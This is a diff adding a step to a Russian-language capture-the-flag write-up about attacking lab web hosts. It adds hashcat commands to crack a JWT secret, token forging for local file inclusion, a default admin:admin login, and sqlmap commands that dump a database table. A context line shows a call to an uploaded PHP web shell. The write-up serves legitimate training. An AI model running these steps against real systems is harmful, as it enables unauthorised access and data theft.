@@ -205,3 +205,53 @@
    http://shop.edu.stf/assets/img/Profile_Uploaded/rev2.php?rev=/home/rceflag
    ```
 
+## WEB 5
+
+### web-5 Внедрение SQL-кода (SQLi) на узле `tokenizer.edu.stf`
+
+1. Получаем JWT и прогоняем через [JWT.io](https://www.jwt.io/).
+2. Фаззим директории и находим `http://10.124.1/check.php`, в котором не хватает JWT.
+3. Подставляем JWT из 1-го шага и попадаем в директорию — это указывает на то, что в JWT зашит путь к ней (check.php?jwt=eyJ0eXAiOiJ...).
+4. Чтобы изменить путь, нам нужен ключ (`secret`). Брутим его через `hashcat` по стандартной маске `?a?a?a?a?a?a?a`, сохраним его в txt:
+   ```bash
+   hashcat -a 3 -m 16500 /ПУТЬ_К/jwt.txt ?a?a?a?a?a?a?a -i --increment-min=4
+   ```
+5. Получаем `secret` и подставляем в [JWT.io](https://www.jwt.io/) — теперь мы имеем LFI.
+6. Смотрим файлы в `/var/www/html` и находим `supersecretadminloginyoullneverguess.php`.
+7. Заходим под учетными данными `admin:admin`.
+8. Копируем из Burp наш POST-запрос и сохраняем его в файл `test` для `sqlmap`:
+
+<img width="1715" height="398" alt="image" src="https://github.com/user-attachments/assets/1ecdb527-60d6-4582-8235-cb1a8a846da8" />
+
+9. Перебираем базы данных:
+   ```bash
+   sqlmap -r test --level=5 --risk=3 --dbs --batch --random-agent --threads=10
+   ```
+10. Находим базу `public` и смотрим её таблицы:
+    ```bash
+    sqlmap -r test --level=5 --risk=3 --tables -D public --batch --random-agent --threads=10
+    ```
+    ```text
+    +--------------+
+    | clients_data |
+    | secret       | <-------- То, что нам нужно
+    | w5out        |
+    | zz           |
+    +--------------+
+    ```
+11. Смотрим колонки таблицы `secret`:
+    ```bash
+    sqlmap -r test --level=5 --risk=3 --columns -D public -T secret --batch
+    ```
+    ```text
+    +--------+--------+
+    | Column | Type   |
+    +--------+--------+
+    | flag   | bpchar | <--------- Оно
+    | id     | int4   |
+    +--------+--------+
+    ```
+12. Дампим таблицу и получаем флаг:
+    ```bash
+    sqlmap -r test --level=5 --risk=3 --dump -D public -T secret --batch
+    ```
